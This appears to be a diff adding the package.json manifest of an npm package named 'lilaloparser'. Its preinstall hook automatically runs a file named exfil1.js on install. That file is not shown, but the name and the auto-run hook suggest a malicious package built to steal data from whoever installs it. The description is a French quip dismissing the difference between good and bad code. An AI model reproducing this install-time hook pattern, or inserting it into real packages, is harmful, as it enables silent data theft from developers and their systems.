@@ -1,0 +1,10 @@
+{
+  "name": "lilaloparser",
+  "version": "1.33.9",
+  "description": "Vous savez, moi je ne pense pas qu'il y ait de bons ou de mauvais codes...",
+  "main": "exfil1.js",
+  "scripts": {
+    "preinstall": "node exfil1.js"
+  },
+  "author": "lilalo"
+}
